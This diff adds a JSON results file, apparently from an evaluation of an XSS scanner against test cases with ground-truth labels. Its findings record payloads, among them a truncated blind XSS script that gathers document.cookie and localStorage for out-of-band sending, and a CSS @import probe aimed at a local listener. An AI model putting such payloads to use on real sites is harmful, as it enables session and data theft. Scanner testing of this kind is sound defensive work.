@@ -1,0 +1,93 @@
+{
+  "phase": "409",
+  "tree": "b03ce6b",
+  "generated": "2026-12-01 19:13:33",
+  "method": "single evaluate_case per previously failed full-gate case; no retries; expected verdict from manifest ground_truth",
+  "controls_valid": true,
+  "rows": [
+    {
+      "case_id": "pos-blind-01",
+      "path": "/r/bo01",
+      "param": "q",
+      "mode": "blind_vuln",
+      "ground_truth": "vulnerable",
+      "context": "blind_oob",
+      "difficulty": "hard",
+      "detected": true,
+      "verdict": "TP",
+      "scan_time_s": 5.49,
+      "findings_count": 1,
+      "requests": 21,
+      "finding_details": [
+        {
+          "type": "blind",
+          "payload": "<script>try{var q='?c='+encodeURIComponent(document.cookie)+'&l='+encodeURIComponent((window.localStorage&&JSON.stringif",
+          "context": "blind_oob",
+          "severity": "high",
+          "confidence": "high"
+        }
+      ],
+      "error": "",
+      "retries": 0,
+      "engine": "sync",
+      "expected_verdict": "TP",
+      "repro_clean": true
+    },
+    {
+      "case_id": "pos-blind-01",
+      "path": "/r/bo01",
+      "param": "q",
+      "mode": "blind_vuln",
+      "ground_truth": "vulnerable",
+      "context": "blind_oob",
+      "difficulty": "hard",
+      "detected": true,
+      "verdict": "TP",
+      "scan_time_s": 4.98,
+      "findings_count": 1,
+      "requests": 37,
+      "finding_details": [
+        {
+          "type": "blind",
+          "payload": "<script>try{var q='?c='+encodeURIComponent(document.cookie)+'&l='+encodeURIComponent((window.localStorage&&JSON.stringif",
+          "context": "blind_oob",
+          "severity": "high",
+          "confidence": "high"
+        }
+      ],
+      "error": "",
+      "retries": 0,
+      "engine": "async",
+      "expected_verdict": "TP",
+      "repro_clean": true
+    },
+    {
+      "case_id": "pos-tb-01",
+      "path": "/r/tb01",
+      "param": "q",
+      "mode": "tb_vuln",
+      "ground_truth": "vulnerable",
+      "context": "time_based_css_import",
+      "difficulty": "hard",
+      "detected": true,
+      "verdict": "TP",
+      "scan_time_s": 2.61,
+      "findings_count": 1,
+      "requests": 237,
+      "finding_details": [
+        {
+          "type": "time_based_xss",
+          "payload": "<style>@import url('http://127.0.0.1:8900/tb_cd0f1ff3');</style>",
+          "context": "time_based_css_import",
+          "severity": "high",
+          "confidence": "high"
+        }
+      ],
+      "error": "",
+      "retries": 0,
+      "engine": "async",
+      "expected_verdict": "TP",
+      "repro_clean": true
+    }
+  ]
+}
